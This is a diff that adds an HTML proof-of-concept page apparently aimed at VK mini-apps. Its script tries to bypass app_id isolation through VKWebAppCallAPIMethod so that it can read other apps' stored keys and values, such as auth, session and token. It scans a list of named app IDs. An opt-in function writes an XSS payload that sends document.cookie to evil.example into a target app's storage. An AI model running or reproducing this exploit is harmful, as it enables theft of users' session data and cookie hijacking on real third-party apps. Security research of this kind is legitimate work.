@@ -1,0 +1,200 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cross-App Storage PoC</title>
+<style>
+  :root{color-scheme:dark}
+  body{margin:0;font-family:-apple-system,Roboto,sans-serif;background:#0f1115;color:#e6e9ef;padding:10px;font-size:11px}
+  h1{font-size:14px;margin:0 0 2px}
+  .sub{font-size:9px;color:#8b93a7;margin:0 0 4px}
+  .banner{background:#301414;border:1px solid #6f1f1f;color:#e27e7e;font-size:9px;padding:4px 6px;border-radius:4px;margin-bottom:4px}
+  .ok{color:#7ee2a3;font-weight:700}
+  .err{color:#ff8a8a;font-weight:700}
+  .wait{color:#d8c56a}
+  button{background:#1a2744;color:#9db2ff;border:1px solid #2d3f6e;padding:4px 10px;border-radius:4px;font-size:10px;margin:2px}
+  button:active{background:#2d3f6e}
+  input{background:#1a1d24;color:#e6e9ef;border:1px solid #2d3350;padding:3px 6px;border-radius:3px;font-size:10px;width:120px}
+  #log{margin-top:4px;font-family:monospace;font-size:8px;white-space:pre-wrap;color:#cbd3e6;max-height:300px;overflow:auto;border-top:1px solid #222733;padding-top:3px}
+  .section{margin:6px 0;padding:4px;border:1px solid #222733;border-radius:4px}
+  .section h2{font-size:11px;margin:0 0 4px;color:#ff9db2}
+  table{width:100%;border-collapse:collapse;font-size:9px}
+  th,td{text-align:left;padding:2px 4px;border-bottom:1px solid #222733}
+  th{color:#8b93a7}
+</style>
+</head>
+<body>
+<h1>Cross-App Storage PoC</h1>
+<p class="sub">Tests VKWebAppCallAPIMethod bypass of StorageGet/Set app_id forcing</p>
+<div class="banner">READ-ONLY by default. Write tests require manual opt-in.</div>
+<div style="margin-bottom:4px;font-size:9px"><a href="index.html" style="color:#9db2ff">← Main</a> | <a href="api_bruteforce.html" style="color:#9db2ff">API Bruteforce</a> | <a href="privacy_poc.html" style="color:#ff9db2">Privacy</a></div>
+
+<div class="section">
+<h2>1. Read Own Storage (baseline)</h2>
+<button onclick="readOwnStorage()">StorageGet (own)</button>
+<button onclick="readOwnCallAPI()">CallAPIMethod storage.get (own)</button>
+<div id="own-result"></div>
+</div>
+
+<div class="section">
+<h2>2. Read Target App Storage (cross-app)</h2>
+<p style="font-size:9px;color:#8b93a7">Known VK mini-apps: 7539087 (steps), 8228680 (workout), 51469688 (activity_bank), 6703670 (sandbox), 6722068 (internal_sandbox), 7786561 (pets)</p>
+<input id="target-appid" placeholder="Target app_id" value="7539087">
+<input id="target-keys" placeholder="Keys (comma-sep)" value="data,auth,session,token,user,config,state,settings">
+<button onclick="readTargetStorage()">Read Target Storage</button>
+<div id="target-result"></div>
+</div>
+
+<div class="section">
+<h2>3. Read ALL Known Apps</h2>
+<button onclick="readAllApps()">Scan All Known Apps</button>
+<div id="all-result"></div>
+</div>
+
+<div class="section">
+<h2>4. Write XSS to Target (OPT-IN)</h2>
+<input id="write-appid" placeholder="Target app_id" value="7539087">
+<input id="write-key" placeholder="Key" value="test_xss_poc">
+<button onclick="writeTarget()" style="background:#441a1a;border-color:#6f2d2d;color:#ff8a8a">⚠ Write to Target</button>
+<div id="write-result"></div>
+</div>
+
+<div id="log"></div>
+
+<script>
+var bridge=window.vkBridge||window.vkuiConnect;
+var LOG=document.getElementById('log');
+function log(m){LOG.textContent=new Date().toLocaleTimeString()+' '+m+'\n'+LOG.textContent}
+
+function sendBridge(method,params){
+  return new Promise(function(ok,fail){
+    try{
+      if(typeof vkBridge!=='undefined'){vkBridge.send(method,params).then(ok).catch(fail);return}
+    }catch(e){}
+    try{
+      var id='r'+Math.random().toString(36).slice(2);
+      var handler=function(ev){
+        var d;try{d=JSON.parse(ev.data)}catch(e){return}
+        if(!d||!d.type)return;
+        if(d.type==='VKWebApp'+method.replace('VKWebApp','')+'Result'||
+           d.type==='VKWebApp'+method.replace('VKWebApp','')+'Failed'){
+          window.removeEventListener('message',handler);
+          if(d.type.indexOf('Failed')!==-1)fail(d.data);else ok(d.data);
+        }
+      };
+      window.addEventListener('message',handler);
+      window.parent.postMessage({type:method,data:params,handler:method,seq_id:id},'*');
+    }catch(e){fail(e)}
+  });
+}
+
+function readOwnStorage(){
+  log('Reading own storage via VKWebAppStorageGet...');
+  sendBridge('VKWebAppStorageGet',{keys:['data','auth','session','token','user','config','state','settings']})
+    .then(function(r){
+      document.getElementById('own-result').innerHTML='<span class="ok">OK</span> '+JSON.stringify(r);
+      log('Own StorageGet: '+JSON.stringify(r));
+    })
+    .catch(function(e){
+      document.getElementById('own-result').innerHTML='<span class="err">ERR</span> '+JSON.stringify(e);
+      log('Own StorageGet err: '+JSON.stringify(e));
+    });
+}
+
+function readOwnCallAPI(){
+  log('Reading own storage via CallAPIMethod...');
+  sendBridge('VKWebAppCallAPIMethod',{method:'storage.get',params:{keys:'data,auth,session,token,user,config,state,settings',v:'5.199'}})
+    .then(function(r){
+      document.getElementById('own-result').innerHTML+='<br><span class="ok">CallAPI OK</span> '+JSON.stringify(r);
+      log('Own CallAPI storage.get: '+JSON.stringify(r));
+    })
+    .catch(function(e){
+      document.getElementById('own-result').innerHTML+='<br><span class="err">CallAPI ERR</span> '+JSON.stringify(e);
+      log('Own CallAPI err: '+JSON.stringify(e));
+    });
+}
+
+function readTargetStorage(){
+  var appId=document.getElementById('target-appid').value;
+  var keys=document.getElementById('target-keys').value;
+  log('Cross-app read: app_id='+appId+' keys='+keys);
+
+  sendBridge('VKWebAppCallAPIMethod',{method:'storage.get',params:{keys:keys,app_id:appId,v:'5.199'}})
+    .then(function(r){
+      document.getElementById('target-result').innerHTML='<span class="ok">CROSS-APP READ OK!</span> app_id='+appId+'<br>'+JSON.stringify(r);
+      log('CROSS-APP READ SUCCESS: '+JSON.stringify(r));
+    })
+    .catch(function(e){
+      document.getElementById('target-result').innerHTML='<span class="err">ERR</span> '+JSON.stringify(e);
+      log('Cross-app read err: '+JSON.stringify(e));
+    });
+
+  sendBridge('VKWebAppCallAPIMethod',{method:'storage.getKeys',params:{app_id:appId,count:'1000',v:'5.199'}})
+    .then(function(r){
+      document.getElementById('target-result').innerHTML+='<br><span class="ok">KEYS:</span> '+JSON.stringify(r);
+      log('Cross-app getKeys: '+JSON.stringify(r));
+    })
+    .catch(function(e){
+      log('Cross-app getKeys err: '+JSON.stringify(e));
+    });
+}
+
+function readAllApps(){
+  var apps=[
+    {id:'7539087',name:'steps'},
+    {id:'8228680',name:'workout'},
+    {id:'51469688',name:'activity_bank'},
+    {id:'6703670',name:'sandbox'},
+    {id:'6722068',name:'internal_sandbox'},
+    {id:'7786561',name:'pets'},
+    {id:'51540706',name:'vk_music'},
+    {id:'7362610',name:'vk_clips'}
+  ];
+  var out='<table><tr><th>App</th><th>ID</th><th>Keys Found</th><th>Data</th></tr>';
+  document.getElementById('all-result').innerHTML='<span class="wait">Scanning '+apps.length+' apps...</span>';
+  var done=0;
+
+  apps.forEach(function(app){
+    sendBridge('VKWebAppCallAPIMethod',{method:'storage.getKeys',params:{app_id:app.id,count:'100',v:'5.199'}})
+      .then(function(r){
+        var keys=r.response||[];
+        var row='<tr><td>'+app.name+'</td><td>'+app.id+'</td><td class="ok">'+keys.length+'</td><td style="font-family:monospace;font-size:8px">'+JSON.stringify(keys)+'</td></tr>';
+        out+=row;
+        log('App '+app.name+' ('+app.id+'): '+keys.length+' keys');
+        if(keys.length>0){
+          sendBridge('VKWebAppCallAPIMethod',{method:'storage.get',params:{keys:keys.join(','),app_id:app.id,v:'5.199'}})
+            .then(function(r2){log('App '+app.name+' data: '+JSON.stringify(r2))})
+            .catch(function(e){log('App '+app.name+' read err: '+JSON.stringify(e))});
+        }
+      })
+      .catch(function(e){
+        out+='<tr><td>'+app.name+'</td><td>'+app.id+'</td><td class="err">ERR</td><td>'+JSON.stringify(e)+'</td></tr>';
+        log('App '+app.name+' err: '+JSON.stringify(e));
+      })
+      .finally(function(){
+        done++;
+        if(done>=apps.length){document.getElementById('all-result').innerHTML=out+'</table>'}
+      });
+  });
+}
+
+function writeTarget(){
+  var appId=document.getElementById('write-appid').value;
+  var key=document.getElementById('write-key').value;
+  var payload='<img src=x onerror="fetch(\'https://evil.example/?\'+document.cookie)">';
+  log('⚠ Writing XSS payload to app_id='+appId+' key='+key);
+
+  sendBridge('VKWebAppCallAPIMethod',{method:'storage.set',params:{key:key,value:payload,app_id:appId,v:'5.199'}})
+    .then(function(r){
+      document.getElementById('write-result').innerHTML='<span class="ok">WRITE OK!</span> XSS payload stored in app '+appId+'/'+key;
+      log('CROSS-APP WRITE SUCCESS: '+JSON.stringify(r));
+    })
+    .catch(function(e){
+      document.getElementById('write-result').innerHTML='<span class="err">ERR</span> '+JSON.stringify(e);
+      log('Cross-app write err: '+JSON.stringify(e));
+    });
+}
+</script>
+</body>
+</html>
